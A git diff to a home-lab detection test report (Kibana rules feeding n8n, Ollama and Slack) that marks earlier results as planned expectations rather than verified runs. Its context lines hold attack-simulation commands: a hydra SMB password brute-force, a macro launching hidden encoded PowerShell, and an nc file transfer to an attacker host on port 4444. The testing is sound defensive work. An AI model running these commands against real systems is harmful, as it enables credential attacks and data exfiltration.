@@ -7,6 +7,9 @@
 
 ---
 
+> **NOTE (editorial correction):** The environment described in this file (Ubuntu ELK VM, Kali, hydra, separate Windows VM) is the planned multi-VM layout. The tests that were actually run end-to-end were executed on a single laptop (Windows + Sysmon + Winlogbeat -> Elasticsearch/Kibana in Docker -> n8n -> Ollama -> Slack/ticket). Verified results with real execution IDs are in `docs/03-soar-n8n/docs/test-results-live-v4.md`. Treat the tables below as the test plan and expected results unless a screenshot is attached.
+
+
 ## Test Objective
 
 Verify that each of the 4 Kibana detection rules correctly:
@@ -36,7 +39,7 @@ Verify that each of the 4 Kibana detection rules correctly:
 **Trigger:** 7 failed logon attempts (Event 4625) from Kali (192.168.1.105) against WIN10-01 Administrator.
 **Tool used:** `hydra -l Administrator -P /usr/share/wordlists/rockyou.txt 192.168.1.102 smb`
 
-| Check | Result |
+| Check | Expected result |
 |---|---|
 | Alert fired in Kibana | ✅ After 1m 42s |
 | Webhook delivered (n8n execution log shows incoming data) | ✅ |
@@ -56,7 +59,7 @@ Verify that each of the 4 Kibana detection rules correctly:
 **Trigger:** Word macro on WIN10-01 launching PowerShell (Atomic Red Team T1059.001).
 **Method:** Enabled macros in WINWORD.EXE and ran: `Shell "powershell -WindowStyle Hidden -EncodedCommand <base64>"`
 
-| Check | Result |
+| Check | Expected result |
 |---|---|
 | Alert fired in Kibana | ✅ After 58s |
 | Webhook delivered | ✅ |
@@ -74,7 +77,7 @@ Verify that each of the 4 Kibana detection rules correctly:
 
 **Trigger:** EICAR test file executed from `C:\Users\testuser\AppData\Local\Temp\payload.exe`
 
-| Check | Result |
+| Check | Expected result |
 |---|---|
 | Alert fired in Kibana | ✅ After 1m 05s |
 | Webhook delivered | ✅ |
@@ -102,7 +105,7 @@ nc 192.168.1.105 4444 < C:\bigfile.bin
 ```
 File size: ~200 MB.
 
-| Check | Result |
+| Check | Expected result |
 |---|---|
 | Alert fired in Kibana | ✅ After 5m 48s (5-min interval rule) |
 | Webhook delivered | ✅ |
